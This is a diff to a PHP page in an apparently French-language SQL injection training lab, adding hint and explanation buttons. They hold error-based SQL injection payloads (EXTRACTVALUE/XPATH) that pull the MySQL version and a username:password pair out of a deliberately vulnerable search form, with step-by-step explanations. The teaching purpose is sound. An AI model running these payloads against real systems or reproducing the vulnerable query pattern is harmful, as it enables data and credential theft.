@@ -20,9 +20,35 @@ Layout::renderHeader("Activité 06 — Erreurs SQL", "Recherche de produits par 
 ?>
 <section class="card vuln-card">
         <h2>Recherche de produits — Version vulnérable</h2>
+        <?php
+        $hintPayloads = json_encode([
+            ['label' => 'Casser la syntaxe SQL (révèle MySQL dans PDO)', 'value' => "'"],
+            ['label' => 'Extraire la version de MySQL via erreur XPATH', 'value' => "' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT VERSION()))) -- -"],
+            ['label' => 'Extraire un compte users via erreur XPATH', 'value' => "' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT CONCAT(username, ':', password) FROM users LIMIT 1))) -- -"],
+        ], JSON_UNESCAPED_UNICODE);
+        $explainItems = json_encode([
+            [
+                'title' => '1) Provoquer une erreur de syntaxe SQL',
+                'code' => "'",
+                'detail' => "• Requête générée : SELECT id, name, price FROM products WHERE name = '''\n• Les 3 apostrophes créent une chaîne non fermée : MySQL lève une erreur 1064.\n• Comme PHP affiche \$e->getMessage(), l'attaquant apprend que le SGBD est MySQL et identifie la structure autour de sa saisie."
+            ],
+            [
+                'title' => '2) Exfiltrer la version MySQL via EXTRACTVALUE',
+                'code' => "' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT VERSION()))) -- -",
+                'detail' => "• « ' » ferme la chaîne name = ''.\n• « AND » force MySQL à évaluer EXTRACTVALUE(xml_doc, xpath_expr).\n• « 0x7e » est le caractère '~' en hexadécimal : il rend volontairement l'expression XPATH invalide.\n• « (SELECT VERSION()) » est d'abord évalué par MySQL, puis CONCAT le colle après '~' (ex : '~8.0.46').\n• MySQL échoue avec « XPATH syntax error: '~8.0.46' » et affiche la donnée dans le message d'erreur.\n• « -- - » commente la quote fermante restante."
+            ],
+            [
+                'title' => '3) Exfiltrer un compte de la table users',
+                'code' => "' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT CONCAT(username, ':', password) FROM users LIMIT 1))) -- -",
+                'detail' => "• Même mécanisme d'erreur XPATH, mais la sous-requête lit la 1re ligne de users (LIMIT 1 est obligatoire car EXTRACTVALUE n'accepte qu'une seule valeur).\n• CONCAT(username, ':', password) renvoie 'admin:admin123', affiché directement dans l'erreur (limitée à ~32 caractères par MySQL)."
+            ],
+        ], JSON_UNESCAPED_UNICODE);
+        ?>
         <button class="hint-button" type="button"
                 data-hint-title="Indice — Erreur de syntaxe SQL"
-                data-hint="Saisissez une apostrophe seule (') pour casser la chaîne SQL et révéler la syntaxe MySQL dans l'exception PDO.">
+                data-hint-target="#name"
+                data-hint="Saisissez une apostrophe seule : ' pour révéler l'erreur MySQL, ou extrayez la version avec : ' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT VERSION()))) -- -"
+                data-hint-payloads="<?= htmlspecialchars($hintPayloads, ENT_QUOTES, 'UTF-8') ?>">
             Indice
         </button>
         <form method="GET">
@@ -46,8 +72,14 @@ Layout::renderHeader("Activité 06 — Erreurs SQL", "Recherche de produits par 
                 <p>Prix : <?= htmlspecialchars((string)$product['price']) ?> DA</p>
             </div>
         <?php endforeach; ?>
-        <div class="message">
-            <strong>Pourquoi c'est vulnérable :</strong> L'affichage brut de <code>$e->getMessage()</code> divulgue le SGBD et la structure de la requête. Masquer l'erreur sans préparer la requête ne suffit pas.
+        <div class="explain-actions">
+            <button class="explain-button" type="button"
+                    data-explain-title="Explication — Injection par erreurs SQL"
+                    data-explain-heading="Analyse de la faille et des payloads"
+                    data-explain-summary="Pourquoi c'est vulnérable :&#10;1. La variable $search est concaténée dans WHERE name = '$search' sans requête préparée.&#10;2. Le bloc catch (PDOException $e) affiche $e->getMessage() directement dans la page HTML.&#10;Même si la requête ne renvoie aucun produit, l'attaquant peut forcer MySQL à déclencher une erreur contenant le résultat d'une sous-requête (Error-Based SQLi)."
+                    data-explain-items="<?= htmlspecialchars($explainItems, ENT_QUOTES, 'UTF-8') ?>">
+                Explication
+            </button>
         </div>
         <?php Layout::renderFooter(true); ?>
 
